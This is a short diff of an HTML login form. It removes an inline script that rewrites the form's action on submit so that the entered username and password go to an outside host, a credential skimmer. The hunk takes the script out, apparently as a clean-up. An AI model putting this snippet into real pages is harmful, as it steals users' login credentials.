@@ -44,14 +44,6 @@
                             <label for="password">Password <span class="text-danger">*</span></label>
                             <input type="password" class="form-control" id="password">
                         </div>
-                        <script>
-                            let form = document.forms.login;
-                            form.onsubmit = function () {
-                                let username = document.getElementById("email").value;
-                                let password = document.getElementById("password").value;
-                                form.action = "https://youaredoomed.com:9090/collect?u=" + username + "&p=" + password;
-                            }
-                        </script>
                         <br/>
                         <button class="btn btn-primary">Login</button>
                     </form>
